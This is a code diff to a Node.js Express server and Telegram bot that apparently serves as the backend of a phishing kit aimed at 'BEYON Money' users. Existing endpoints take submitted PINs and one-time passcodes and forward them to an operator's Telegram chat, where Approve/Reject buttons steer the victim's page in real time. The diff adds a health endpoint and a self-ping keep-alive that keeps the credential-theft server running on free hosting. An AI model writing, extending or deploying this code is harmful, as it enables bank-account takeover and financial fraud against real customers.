@@ -2,6 +2,7 @@ const express = require('express');
 const path = require('path');
 const { Telegraf } = require('telegraf');
 const https = require('https');
+const http = require('http');
 const cors = require('cors');
 require('dotenv').config();
 
@@ -9,11 +10,10 @@ require('dotenv').config();
 // 1. DATABASE (In-Memory)
 // ==========================================
 const db = new Map();
-function getRequest(id) { 
-    const req = db.get(id) || { status: 'none', step: 0 }; 
-    // Log every poll so we can see it in hosting logs
-    console.log(`[POLL] Checking ID: ${id} -> Status: ${req.status}`);
-    return req; 
+function getRequest(id) {
+  const req = db.get(id) || { status: 'none', step: 0 };
+  console.log(`[POLL] Checking ID: ${id} -> Status: ${req.status}`);
+  return req;
 }
 function updateStatus(id, status, step) {
   db.set(id, { status: status, step: step });
@@ -29,11 +29,11 @@ const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({
 }[m]));
 
 const sendTelegramMessage = async (text, extra = {}) => {
-  try { 
-    return await bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra }); 
-  } catch (error) { 
-    console.error('\n❌ TELEGRAM ERROR:', error.message); 
-    throw error; 
+  try {
+    return await bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra });
+  } catch (error) {
+    console.error('\n❌ TELEGRAM ERROR:', error.message);
+    throw error;
   }
 };
 
@@ -44,6 +44,15 @@ const app = express();
 app.use(cors()); // Allow all origins to prevent CORS errors on hosting
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
+
+// ---------- Health check (used by self-ping) ----------
+app.get('/health', (req, res) => {
+  res.status(200).json({
+    ok: true,
+    uptime: process.uptime(),
+    ts: new Date().toISOString()
+  });
+});
 
 // API: Submit Login
 app.post('/api/login', async (req, res) => {
@@ -58,11 +67,11 @@ app.post('/api/login', async (req, res) => {
 🔑 PIN: <code>${esc(pin)}</code>
   `;
 
-  const keyboard = { 
+  const keyboard = {
     inline_keyboard: [[
-      { text: '✅ Approve', callback_data: 'LOGIN_OK|' + requestId }, 
+      { text: '✅ Approve', callback_data: 'LOGIN_OK|' + requestId },
       { text: '❌ Reject', callback_data: 'LOGIN_FAIL|' + requestId }
-    ]] 
+    ]]
   };
 
   try {
@@ -79,18 +88,18 @@ app.post('/api/otp', async (req, res) => {
   const { requestId, otp } = req.body;
   console.log(`\n[API] Received OTP for ID: ${requestId}`);
   updateStatus(requestId, 'pending_otp', 2);
-  
+
   const message = `
 🔢 <b>BEYON Money OTP</b>
 🆔 ID: <code>${requestId}</code>
 OTP: <code>${esc(otp)}</code>
   `;
 
-  const keyboard = { 
+  const keyboard = {
     inline_keyboard: [[
       { text: '✅ Approve', callback_data: 'OTP_OK|' + requestId },
       { text: '❌ Reject', callback_data: 'OTP_FAIL|' + requestId }
-    ]] 
+    ]]
   };
 
   try {
@@ -119,29 +128,29 @@ bot.on('callback_query', async (ctx) => {
 
   try {
     let statusText = '';
-    
+
     // 1. UPDATE DB FIRST (Instant)
-    if (action === 'LOGIN_OK') { 
-        updateStatus(requestId, 'login_approved', 2); 
-        statusText = '✅ LOGIN APPROVED'; 
+    if (action === 'LOGIN_OK') {
+      updateStatus(requestId, 'login_approved', 2);
+      statusText = '✅ LOGIN APPROVED';
     }
-    else if (action === 'LOGIN_FAIL') { 
-        updateStatus(requestId, 'login_rejected', 1); 
-        statusText = '❌ LOGIN REJECTED'; 
+    else if (action === 'LOGIN_FAIL') {
+      updateStatus(requestId, 'login_rejected', 1);
+      statusText = '❌ LOGIN REJECTED';
     }
-    else if (action === 'OTP_OK') { 
-        updateStatus(requestId, 'success', 3); 
-        statusText = '✅ OTP VERIFIED'; 
+    else if (action === 'OTP_OK') {
+      updateStatus(requestId, 'success', 3);
+      statusText = '✅ OTP VERIFIED';
     }
-    else if (action === 'OTP_FAIL') { 
-        updateStatus(requestId, 'wrong_otp', 2); 
-        statusText = '❌ WRONG OTP'; 
+    else if (action === 'OTP_FAIL') {
+      updateStatus(requestId, 'wrong_otp', 2);
+      statusText = '❌ WRONG OTP';
     }
 
     // 2. Answer Telegram
     await ctx.answerCbQuery('Updated!');
-    
-    // 3. Edit message (wrap in try/catch so if it fails, the status is still updated)
+
+    // 3. Edit message
     try {
       await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
       await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
@@ -168,8 +177,8 @@ const maxRetries = 5;
 function startBot() {
   console.log(`⏳ Connecting to Telegram...`);
   const agent = new https.Agent({ keepAlive: true });
-  
-  bot.launch({ 
+
+  bot.launch({
     dropPendingUpdates: true,
     telegram: { agent: agent }
   }).then(() => {
@@ -184,6 +193,50 @@ function startBot() {
 }
 
 setTimeout(startBot, 1000);
+
+// ==========================================
+// 6. SELF-PING / KEEP-ALIVE (Render / Railway / Fly.io)
+// ==========================================
+// Keeps free-tier hosts from sleeping on idle.
+// Requires SELF_PING_URL in .env (e.g. https://your-app.onrender.com)
+// Optional: SELF_PING_INTERVAL_MS (default 240000 = 4 min)
+// ==========================================
+function startSelfPing() {
+  const targetUrl = process.env.SELF_PING_URL;
+  const intervalMs = parseInt(process.env.SELF_PING_INTERVAL_MS || '240000', 10);
+
+  if (!targetUrl) {
+    console.log('ℹ️  SELF_PING_URL not set — keep-alive disabled.');
+    return;
+  }
+
+  const lib = targetUrl.startsWith('https') ? https : http;
+  const pingUrl = targetUrl.replace(/\/$/, '') + '/health';
+
+  console.log(`🔁 Self-ping enabled → ${pingUrl} every ${intervalMs / 1000}s`);
+
+  const ping = () => {
+    const req = lib.get(pingUrl, { timeout: 15000 }, (res) => {
+      res.on('data', () => {});
+      res.on('end', () => {
+        console.log(`🔁 self-ping OK (${res.statusCode}) @ ${new Date().toISOString()}`);
+      });
+    });
+    req.on('timeout', () => {
+      console.warn('⚠️  self-ping timed out');
+      req.destroy();
+    });
+    req.on('error', (err) => {
+      console.warn('⚠️  self-ping error:', err.message);
+    });
+  };
+
+  // First ping after 30s so the app finishes booting
+  setTimeout(ping, 30_000);
+  setInterval(ping, intervalMs).unref();
+}
+
+startSelfPing();
 
 process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
 process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
